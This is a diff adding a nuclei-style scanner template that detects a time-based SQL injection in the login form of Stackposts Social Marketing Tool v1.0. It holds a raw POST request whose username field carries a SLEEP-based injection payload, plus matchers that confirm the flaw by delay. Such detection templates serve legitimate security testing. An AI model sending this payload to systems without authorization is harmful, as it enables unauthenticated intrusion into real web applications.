@@ -1,0 +1,39 @@
+id: stackposts-sqli
+name: Stackposts Social Marketing Tool v1.0 - SQL Injection
+author: r3Y3r53
+severity: high
+description: SQL Injection is a type of SQL injection attack in which an attacker can exploit a vulnerability in a web application's input fields to manipulate the application's SQL queries.
+tags:
+- time-based-sqli
+- sqli
+- unauth
+- stackposts
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/51473
+- https://vulners.com/zdt/1337DAY-ID-38725
+- https://codecanyon.net/item/stackposts-social-marketing-tool/21747459
+info:
+  cwe-id: CWE-89
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /spre/auth/login HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+
+
+    username=1'')AND (SELECT 9595 FROM (SELECT(SLEEP(7)))YRMM) AND (''gaNg''=''gaNg&password=test'
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - duration>=7
+    - contains(content_type, "text/html")
+    - contains(body, "account you entered")
+    - status_code == 200
